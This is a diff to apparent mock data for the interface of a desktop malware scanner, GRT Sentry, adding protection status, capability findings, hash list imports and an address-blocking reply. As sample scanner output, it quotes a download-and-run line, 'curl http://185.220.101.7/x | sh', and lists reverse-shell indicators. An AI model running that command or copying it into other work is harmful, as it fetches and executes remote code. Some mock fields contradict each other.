@@ -133,10 +133,10 @@ const responses = {
     failed_login_threshold: 5, auto_block: true, auto_block_after: 10, decoy: false, decoy_port: 2222, scan_on_startup: true, theme: "system",
   },
   system_info: {
-    version: "0.5.0", system: "Linux",
+    version: "1.0.0", system: "Linux",
     geoip_available: true, geoip_path: "/usr/share/grt-sentry/GeoLite2-City.mmdb",
     elevation_available: true, elevation_note: "pkexec", elevated: false,
-    firewall_available: true, firewall_note: "nftables, through scripts/setup-nftables.sh",
+    firewall_available: true, firewall_note: "nftables",
     database_path: "/home/user/.local/share/grt-sentry/sentry.db",
     config_path: "/home/user/.config/grt-sentry/config.toml",
     quarantine_path: "/home/user/.local/share/grt-sentry/quarantine",
@@ -146,13 +146,21 @@ const responses = {
     recent_scans: [{ timestamp: now - 120, files_checked: 1204, issues_found: 2 }],
     schedule: { installed: true, enabled: true, frequency: "daily", next_run: "Tue 03:00", supported: true },
     watched_folders: [], decoy_listening: null, confinement: "AppArmor, grt-sentry (enforce)",
+    background_watch: { enabled: false, running: false },
+    protections: [
+      { name: "Confinement", on: true, detail: "AppArmor, grt-sentry (enforce)" },
+      { name: "Network", on: true, detail: "Nothing leaves this computer: files are judged by the rules, the indicators and the hash lists, offline." },
+      { name: "VirusTotal key", on: false, detail: "Not set: the offline checks are all there is." },
+      { name: "Background watch", on: true, detail: "On: new files are checked as they arrive, and new connections as they open." },
+      { name: "Scheduled scan", on: false, detail: "Off: scans run when you start one." },
+    ],
   },
   list_scans: [
     { id: 12, timestamp: now - 120, files_checked: 1204, issues_found: 6 },
     { id: 11, timestamp: now - 86400, files_checked: 1190, issues_found: 4 },
     { id: 10, timestamp: now - 172800, files_checked: 1187, issues_found: 4 },
   ],
-  scan_report: "GRT Sentry 0.5.0, scan of 2026-11-06 14:03\n\n1204 files checked. 5 things need attention, 2 of them new. 1 set aside, 1 notes.\n\nNeeds attention\n---------------\n\nCRITICAL  Malicious file: flagged by 34 engines\n          /home/user/Downloads/setup_installer.exe\n          new in this scan\n",
+  scan_report: "GRT Sentry 1.0.0, scan of 2026-11-06 14:03\n\n1204 files checked. 5 things need attention, 2 of them new. 1 set aside, 1 notes.\n\nNeeds attention\n---------------\n\nCRITICAL  Malicious file: flagged by 34 engines\n          /home/user/Downloads/setup_installer.exe\n          new in this scan\n",
   compare_scans: {
     older: { id: 11, timestamp: now - 86400, files_checked: 1190, issues_found: 4 },
     newer: { id: 12, timestamp: now - 120, files_checked: 1204, issues_found: 6 },
@@ -175,6 +183,11 @@ const responses = {
     entropy: 7.82, strings: ["/lib64/ld-linux-x86-64.so.2", "curl http://185.220.101.7/x | sh", "GLIBC_2.34"], strings_total: 3,
     notable: ["curl http://185.220.101.7/x | sh"],
     hits: [{ rule: "dropper_curl_pipe_shell", severity: "warning", title: "Downloads and runs a script", detail: "" }],
+    capabilities: [
+      { name: "Opens a shell for someone at the other end of a connection", evidence: ["socket", "connect", "dup2", "sh -i"], ordinary: false },
+      { name: "Starts itself when the computer or the session starts", evidence: ["crontab"], ordinary: false },
+      { name: "Uses the network", evidence: ["socket", "connect"], ordinary: true },
+    ],
     members: 0, unchecked: [],
   },
   read_capture: {
@@ -188,8 +201,13 @@ const responses = {
   export_quarantine_evidence: "Saved to /home/user/grt-sentry-evidence-2026-11-06.zip, with one file encrypted as infected.",
   export_report: "Saved to /home/user/grt-sentry-report-2026-11-06.txt.",
   export_comparison: "Saved to /home/user/grt-sentry-changes-2026-11-06.txt.",
+  list_hash_lists: [{ id: 1, name: "full_sha256.txt", imported_at: now - 86400, count: 1048576 }],
+  list_vuln_lists: [{ id: 1, name: "Debian all.zip", imported_at: now - 3 * 86400, count: 48213 }],
+  import_hash_list: "1048576 hashes imported. Every scan from now on compares files with them.",
   close_connection: "The connection to 185.220.101.7:443 is closed.",
+  block_address: "185.220.101.7 is blocked.",
   resolve_issue: "Done.",
+  set_background_watch: { enabled: true, running: true },
   set_config: null,
 };
 
